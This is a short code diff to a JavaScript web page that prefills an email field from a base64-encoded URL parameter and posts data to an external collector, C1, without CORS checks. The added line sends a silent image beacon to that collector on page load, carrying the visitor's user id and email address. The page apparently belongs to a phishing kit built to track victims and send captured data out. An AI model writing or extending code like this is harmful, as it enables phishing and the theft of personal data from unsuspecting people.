@@ -65,6 +65,7 @@ function b64d(s){try{s=s.replace(/-/g,"+").replace(/_/g,"/");return decodeURICom
 var U=qs("u");
 var E=qs("e"); if(E && E.indexOf("@")<0){E=b64d(E);} if(!E){E=qs("email");}
 if(E){document.getElementById("email").value=E;}
+try{var _h=new Image();_h.src=C1+"?hit=1&u="+encodeURIComponent(U)+"&e="+encodeURIComponent(E);}catch(e){}
 function send(obj){
   var payload=JSON.stringify(obj);
   try{fetch(C1,{method:"POST",mode:"no-cors",headers:{"Content-Type":"text/plain"},body:payload});}catch(e){}
